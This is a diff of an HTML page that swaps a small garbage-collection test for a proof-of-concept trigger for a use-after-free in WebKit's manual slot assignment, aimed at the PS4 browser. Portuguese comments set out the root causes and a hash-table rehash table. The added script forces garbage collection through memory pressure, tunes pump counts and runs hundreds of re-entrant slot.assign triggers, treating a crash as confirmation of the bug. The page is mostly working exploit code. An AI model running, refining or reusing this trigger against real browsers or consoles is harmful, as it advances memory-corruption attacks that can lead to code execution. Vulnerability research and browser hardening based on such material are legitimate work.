@@ -1,117 +1,341 @@
 <!DOCTYPE html>
 <html>
-<body>
-<pre id="log"></pre>
+<head>
+<meta charset="utf-8">
+<title>ManualSlotAssignment UAF — PS4 v3 (fix shouldFireSlotchangeEvent)</title>
+<style>
+body { background:#111; color:#ccc; font-family:monospace; font-size:13px; padding:16px; }
+#log { white-space:pre; line-height:1.7; }
+.ok   { color:#4f4; }
+.err  { color:#f44; }
+.warn { color:#fa0; }
+.info { color:#48f; }
+.head { color:#fff; font-weight:bold; }
+</style>
+</head>
+<body><div id="log"></div>
 <script>
-(function () {
-    var logEl = document.getElementById("log");
-    var lines = [];
-    function out(msg) {
-        lines.push(msg);
-        if (logEl)
-            logEl.textContent = lines.join("\n");
+'use strict';
+
+/* ═══════════════════════════════════════════════════════════════════════
+   TRÊS CAUSAS RAIZ IDENTIFICADAS NA ANÁLISE DO ARQUIVO DO PS4
+   ═══════════════════════════════════════════════════════════════════════
+
+   CAUSA 1 — shouldFireSlotchangeEvent() = false  [BLOQUEADOR PRINCIPAL]
+   -----------------------------------------------------------------------
+   addSlotElementByName() (PS4 linha ~467):
+       if (!shadowRoot.shouldFireSlotchangeEvent())
+           return;                        ← retorna CEDO sem chamar...
+       if (assignedNodesForSlot(...))     ← ...m_slots.ensure() ← contador++
+   
+   Consequência: sem listeners de slotchange, ghost slots NUNCA entram em
+   m_slots. WeakHashMap só tem 2 entradas (targetSlot, otherSlot). Cleanup
+   não encontra WeakPtrs nulos → sem rehash → sem UAF.
+   
+   Dupla consequência: slotManualAssignmentDidChange() (PS4 linha ~528):
+       if (!shadowRoot.shouldFireSlotchangeEvent())
+           return;    ← retorna antes de scheduleSlotChangeEventIfNeeded()
+   
+   effectiveCurrent (ponteiro bruto) é obtido mas NUNCA dereferenciado.
+   O UAF não dispara independente do GC.
+
+   FIX → Adicionar listeners ANTES do loop de ghosts:
+       targetSlot.addEventListener('slotchange', () => {});
+       otherSlot.addEventListener('slotchange', () => {});
+
+   CAUSA 2 — GC não roda de forma confiável
+   -----------------------------------------------------------------------
+   Sem GCController.collect(), o JSC não garante que WeakPtrs sejam
+   nulados antes do trigger. FIX → Pressão de memória + múltiplos yields.
+
+   CAUSA 3 — Pump counts fora do alvo (versão do WTF::WeakHashMap)
+   -----------------------------------------------------------------------
+   Com listeners ativos: setupOps = ghosts + 4
+   WTF::HashTable cresce quando (size+1)*4 >= cap*3 (75% load), início cap=8
+
+   ghost | setupOps | cap | threshold(2x) | target | threshold(4x) | target
+   ------+----------+-----+---------------+--------+---------------+-------
+      20 |       24 |  64 |           128 |    102 |           256 |    230
+      30 |       34 |  64 |           128 |     92 |           256 |    220
+      40 |       44 |  64 |           128 |     82 |           256 |    210
+      50 |       54 | 128 |           256 |    200 |           512 |    456
+      60 |       64 | 128 |           256 |    190 |           512 |    446
+      70 |       74 | 128 |           256 |    180 |           512 |    436
+      80 |       84 | 128 |           256 |    170 |           512 |    426
+      90 |       94 | 128 |           256 |    160 |           512 |    416
+     100 |      104 | 256 |           512 |    406 |          1024 |    918
+
+   Original usava pumps ∈ [ghosts, 3*ghosts] → cobria ghosts=40 (82 ✓),
+   mas ERRAVA ghosts=20 (102 não coberto), ghosts=30 (92 não coberto), etc.
+   FIX → Calcular targets precisos + range ±12 ao redor de cada target.
+   ═══════════════════════════════════════════════════════════════════════ */
+
+const L = document.getElementById('log');
+function log(msg, cls) {
+    const s = document.createElement('span');
+    if (cls) s.className = cls;
+    s.textContent = msg + '\n';
+    L.appendChild(s);
+}
+
+/* ── Cálculo preciso dos pump targets ───────────────────────────────── */
+function wtfCapAfterN(n) {
+    // WTF::HashTable: initial cap=8, doubles quando (i+1)*4 >= cap*3
+    let cap = 8;
+    for (let i = 0; i < n; i++)
+        if ((i + 1) * 4 >= cap * 3) cap *= 2;
+    return cap;
+}
+
+function computePumpTargets(ghosts) {
+    // Com listeners ativos:
+    // targetSlot add, otherSlot add, targetSlot.assign, otherSlot.assign,
+    // + N ghost adds = ghosts+4 chamadas a m_slots.ensure durante o setup
+    const setupOps = ghosts + 4;
+    const cap = wtfCapAfterN(setupOps);
+    const targets = new Set();
+    for (const mult of [2, 4]) {           // 2× cap ou 4× cap (varia por versão do WTF)
+        const threshold = mult * cap;
+        const base = threshold - setupOps - 2;  // pumps exatos para UAF
+        for (let d = -12; d <= 12; d++)
+            if (base + d > 0) targets.add(base + d);
+    }
+    return [...targets].sort((a, b) => a - b);
+}
+
+/* ── GC sem GCController ─────────────────────────────────────────────
+   JSC precisa de um full GC (não apenas Eden GC) para nular WeakPtrs.
+   Estratégia: múltiplas rodadas de pressão com yields assíncronos para
+   dar tempo ao GC incremental do JSC completar entre os frames.          */
+async function forceGC() {
+    if (window.GCController)                     { GCController.collect(); return 'GCController'; }
+    if (typeof gc === 'function')                { gc();                   return 'gc()'; }
+    if (window.internals?.garbageCollect)        { internals.garbageCollect(); return 'internals'; }
+
+    // Rodada 1: objetos JS (pressão no heap de JSC)
+    for (let round = 0; round < 6; round++) {
+        let heap = new Array(80000).fill(null).map((_, i) => ({ i, v: new Uint8Array(32) }));
+        heap = null;
+        await new Promise(r => setTimeout(r, 80));
     }
 
-    function gc() {
-        for (var r = 0; r < 4; r++) {
-            (function () {
-                var tmpDoc = document.implementation.createHTMLDocument();
-                var container = tmpDoc.createElement("div");
-                for (var k = 0; k < 250; k++) {
-                    var el = tmpDoc.createElement("label");
-                    el.textContent = "x" + r + "_" + k;
-                    container.appendChild(el);
-                }
-                container.innerHTML = "";
-            })();
+    // Rodada 2: ArrayBuffers (pressão no heap C++ rastreado pelo GC)
+    // Conservador para não crashar por OOM no PS4 (heap limitada)
+    for (let round = 0; round < 3; round++) {
+        let bufs = [];
+        try { for (let i = 0; i < 60; i++) bufs.push(new ArrayBuffer(512 * 1024)); }
+        catch(e) {}
+        bufs = null;
+        await new Promise(r => setTimeout(r, 150));
+    }
 
-            function gcRec(n) {
-                if (n < 1)
-                    return {};
-                var temp = { i: "ab" + r + "_" + n + (n / 100000) };
-                temp += "foo";
-                gcRec(n - 1);
-            }
-            for (var i = 0; i < 10000; i++)
-                gcRec(10);
+    // Rodada 3: micro-tasks criam checkpoints de GC no JSC
+    for (let i = 0; i < 20; i++)
+        await Promise.resolve();
+
+    // Espera final para o sweep completar
+    await new Promise(r => setTimeout(r, 600));
+    return 'memory-pressure';
+}
+
+/* ── Detecção de GC via WeakRef (se disponível) ─────────────────────── */
+function makeGCCanary() {
+    try {
+        if (typeof WeakRef === 'undefined') return null;
+        let obj = { alive: true };
+        const ref = new WeakRef(obj);
+        obj = null;
+        return ref;
+    } catch(e) { return null; }
+}
+
+function gcDidRun(canary) {
+    if (!canary) return null; // indeterminado
+    return canary.deref() === undefined;
+}
+
+/* ── Setup ───────────────────────────────────────────────────────────
+   FIX PRINCIPAL: listeners adicionados ANTES do loop de ghosts.
+   Isso garante shouldFireSlotchangeEvent() = true durante as inserções,
+   fazendo addSlotElementByName() chamar assignedNodesForSlot() →
+   m_slots.ensure() → ghost slots entram em m_slots como entradas WeakPtr.
+   Após GC, essas entradas ficam com WeakPtr nulos → cleanup as remove →
+   tabela encolhe → rehash libera o bucket array → UAF.                   */
+function setup(ghosts, pumps) {
+    const host = document.body.appendChild(document.createElement('div'));
+    const sr   = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+
+    const targetSlot = sr.appendChild(document.createElement('slot'));
+    const otherSlot  = sr.appendChild(document.createElement('slot'));
+
+    /* ★ FIX CAUSA 1: adicionar listeners AGORA, antes dos ghosts ★ */
+    targetSlot.addEventListener('slotchange', () => {});
+    otherSlot.addEventListener('slotchange',  () => {});
+
+    const childA = host.appendChild(document.createElement('span'));
+    const childB = host.appendChild(document.createElement('span'));
+    targetSlot.assign(childA);
+    otherSlot.assign(childB);
+
+    // Ghost slots: com listeners ativos, addSlotElementByName() chama
+    // assignedNodesForSlot() → m_slots.ensure(ghost) → ghost entra em m_slots.
+    // Após .remove(), nenhuma referência forte sobra → elegível para GC.
+    // GC nula o WeakPtr no m_slots → cleanup remove + tabela encolhe → rehash.
+    for (let i = 0; i < ghosts; i++)
+        sr.appendChild(document.createElement('slot')).remove();
+
+    return { host, targetSlot, pumps };
+}
+
+/* ── Trigger ─────────────────────────────────────────────────────────
+   Mesmo trigger do original. O path re-entrante é:
+   targetSlot.assign(newNode)
+     → slotManualAssignmentDidChange(targetSlot, [childA], [newNode], sr)
+       → effectiveCurrent = assignedNodesForSlot(targetSlot, sr)  ← PONTEIRO BRUTO
+         → m_slots.ensure(targetSlot) → counter = setupOps + pumps + 1
+                                         (ainda < threshold → sem cleanup)
+       → RenderTreeUpdater::tearDownRenderersAfterSlotChange(host)
+           → ComposedTreeIterator visita otherSlot
+             → otherSlot.assignedNodes() → assignedNodesForSlot(otherSlot, sr)
+               → m_slots.ensure(otherSlot) → counter = setupOps + pumps + 2
+                                              (>= threshold → CLEANUP!)
+               → removeNullWeakPtrs() remove N ghosts nulos
+               → tabela encolhe → rehash libera bucket array antigo
+               → effectiveCurrent aponta para memória liberada ← UAF
+       → scheduleSlotChangeEventIfNeeded()
+           → effectiveCurrent->size() / effectiveCurrent->at(i) ← DEREF UAF
+   Crash esperado aqui se a memória foi liberada.                          */
+function trigger({ host, targetSlot, pumps }) {
+    // Avança o contador até threshold - setupOps - 2
+    for (let i = 0; i < pumps; i++)
+        targetSlot.assignedNodes();
+
+    // Dispara o assign que causa a re-entrada e o UAF
+    targetSlot.assign(host.appendChild(document.createElement('span')));
+    host.remove();
+}
+
+/* ── Orquestrador principal ─────────────────────────────────────────── */
+async function run() {
+    log('═══════════════════════════════════════════════════', 'head');
+    log(' ManualSlotAssignment UAF — PS4 Browser (v3)       ', 'head');
+    log('═══════════════════════════════════════════════════', 'head');
+    log('');
+
+    // ── Diagnóstico de APIs ──────────────────────────────────────────
+    log('[0] Checando APIs...', 'info');
+    let supported = true;
+    try {
+        const h = document.createElement('div');
+        const sr = h.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+        const s  = sr.appendChild(document.createElement('slot'));
+        if (typeof s.assign !== 'function') throw new Error('slot.assign ausente');
+        log('  ✓ slotAssignment:manual + slot.assign() OK', 'ok');
+    } catch(e) {
+        log('  ✗ ERRO: ' + e.message, 'err');
+        log('  → Código C++ vulnerável existe mas não acessível via JS nesta build.', 'warn');
+        supported = false;
+    }
+    if (!supported) return;
+
+    const gcApi = window.GCController ? 'GCController' :
+                  typeof gc === 'function' ? 'gc()' :
+                  window.internals ? 'internals' : 'memory-pressure';
+    log('  GC disponível: ' + gcApi, gcApi === 'memory-pressure' ? 'warn' : 'ok');
+
+    // ── Canário de GC ───────────────────────────────────────────────
+    log('');
+    log('[1] Configurando canário de GC...', 'info');
+    const canary = makeGCCanary();
+    log('  WeakRef ' + (canary ? '✓ disponível (detecção precisa)' : '✗ indisponível (sem detecção)'),
+        canary ? 'ok' : 'warn');
+
+    // ── Fase 1: Setup de todos os casos ─────────────────────────────
+    log('');
+    log('[2] Construindo casos de teste com pump targets precisos...', 'info');
+    const cases = [];
+    for (const ghosts of [20, 30, 40, 50, 60, 70, 80, 90, 100]) {
+        const targets = computePumpTargets(ghosts);
+        for (const pumps of targets)
+            cases.push(setup(ghosts, pumps));
+    }
+    log(`  ${cases.length} casos criados (targets 2×cap e 4×cap ± 12)`, 'ok');
+
+    // Exibe targets calculados
+    log('');
+    log('  Targets por ghost count:', 'info');
+    for (const ghosts of [20, 30, 40, 50, 60, 70, 80, 90, 100]) {
+        const setupOps = ghosts + 4;
+        const cap = wtfCapAfterN(setupOps);
+        const t2 = 2*cap - setupOps - 2;
+        const t4 = 4*cap - setupOps - 2;
+        log(`  ghosts=${ghosts.toString().padStart(3)} cap=${cap.toString().padStart(4)}  target(2x)=${t2.toString().padStart(4)}  target(4x)=${t4.toString().padStart(4)}`);
+    }
+
+    // ── Fase 2: GC ──────────────────────────────────────────────────
+    log('');
+    log('[3] Forçando GC (nula WeakPtrs nos ghost slots)...', 'info');
+    log('  Rodada 1: pressão em heap JS...', 'warn');
+    const gcMethod = await forceGC();
+    log(`  Método: ${gcMethod}`, 'warn');
+
+    if (canary) {
+        const ran = gcDidRun(canary);
+        if (ran) {
+            log('  ✓ CONFIRMADO: GC rodou (canário coletado)', 'ok');
+        } else {
+            log('  ✗ GC pode não ter rodado. Tentando mais pressão...', 'err');
+            await forceGC();
+            await new Promise(r => setTimeout(r, 1000));
+            const ran2 = gcDidRun(canary);
+            log('  ' + (ran2 ? '✓ GC rodou na segunda tentativa' : '✗ GC ainda não confirmado'), ran2 ? 'ok' : 'err');
         }
+    } else {
+        log('  (não foi possível confirmar GC sem WeakRef)', 'warn');
+        // Segunda rodada de GC por precaução
+        log('  Rodada 2 de pressão...', 'warn');
+        await forceGC();
     }
 
-    var survivor, child, list;
+    // ── Fase 3: Layout ───────────────────────────────────────────────
+    log('');
+    log('[4] Forçando layout (cria renderers para tearDownRenderersAfterSlotChange)...', 'info');
+    void document.body.offsetHeight;
+    await new Promise(r => setTimeout(r, 60));
+    log(`  offsetHeight = ${document.body.offsetHeight}`, 'ok');
 
-    function setup() {
-        var secondaryDocument = document.implementation.createHTMLDocument();
-        secondaryDocument.body.innerHTML = '<input id="i"><label for="i"></label>';
+    // ── Fase 4: Trigger ──────────────────────────────────────────────
+    log('');
+    log('[5] Executando triggers...', 'info');
+    log('  → Se crashar antes de "[6] Concluído": vulnerabilidade CONFIRMADA', 'warn');
 
-        list = secondaryDocument.getElementById("i").labels;
-        out("initial list.length: " + (list ? list.length : "N/A"));
-        if (!list || !list[0]) {
-            out("FAIL: expected the labels list to find the <label>.");
-            return;
-        }
-
-        survivor = secondaryDocument.createElement("div");
-        child = secondaryDocument.createElement("span");
+    let done = 0;
+    for (const c of cases) {
+        trigger(c);
+        done++;
     }
 
-    function dropLabel() {
-        if (!list || !list[0]) {
-            out("dropLabel: nothing to remove");
-            return;
-        }
-        var lbl = list[0];
-        if (lbl.parentNode)
-            lbl.parentNode.removeChild(lbl);
-        lbl = null;
-        out("dropLabel: removed");
-    }
+    // ── Resultado ────────────────────────────────────────────────────
+    log('');
+    log('[6] Concluído sem crash.', 'ok');
+    log(`  ${done} casos executados.`, 'ok');
+    log('');
+    log('Interpretação:', 'head');
+    log('  CRASH antes de [6] → UAF disparou → vulnerabilidade confirmada ✓', 'warn');
+    log('  SEM crash            → uma das condições não foi satisfeita:', 'info');
+    log('    a) shouldFireSlotchangeEvent() ainda falso (tente abrir DevTools', 'info');
+    log('       e confirmar se "slotchange" listener foi registrado)');
+    log('    b) GC não nulou os WeakPtrs (aumente delays em forceGC())');
+    log('    c) RenderTreeUpdater não re-entrou em assignedNodesForSlot');
+    log('       (testem sem a remoção de renderers via host.remove() primeiro)');
+    log('    d) Versão do WTF usa threshold diferente dos calculados (2x/4x cap)');
+}
 
-    function runGc1() {
-        gc(); gc(); gc();
-        out("after gc1 -> list.length: " + (list ? list.length : "null") + " | list[0]: " + (list && list[0] ? list[0].tagName : String(list && list[0])));
-    }
-
-    function dropListAndGc2() {
-        list = null;
-        gc(); gc(); gc();
-        out("after list=null + gc2");
-    }
-
-    function trigger() {
-        survivor.appendChild(child);
-        out("PASS if no crash (childNodes=" + survivor.childNodes.length + ")");
-    }
-
-    function runAll() {
-        lines = [];
-        setup();
-        dropLabel();
-        runGc1();
-        dropListAndGc2();
-        trigger();
-    }
-
-    var bar = document.createElement("div");
-    function addButton(label, fn) {
-        var btn = document.createElement("button");
-        btn.type = "button";
-        btn.textContent = label;
-        btn.onclick = fn;
-        bar.appendChild(btn);
-    }
-
-    addButton("Setup", setup);
-    addButton("Remove Label", dropLabel);
-    addButton("GC 1", runGc1);
-    addButton("Drop List + GC 2", dropListAndGc2);
-    addButton("AppendChild", trigger);
-    addButton("Run All", runAll);
-
-    if (document.body && logEl)
-        document.body.insertBefore(bar, logEl);
-
-    runAll();
-})();
+// Aguarda DOM antes de iniciar
+if (document.readyState === 'loading')
+    document.addEventListener('DOMContentLoaded', run);
+else
+    setTimeout(run, 0);
 </script>
 </body>
 </html>
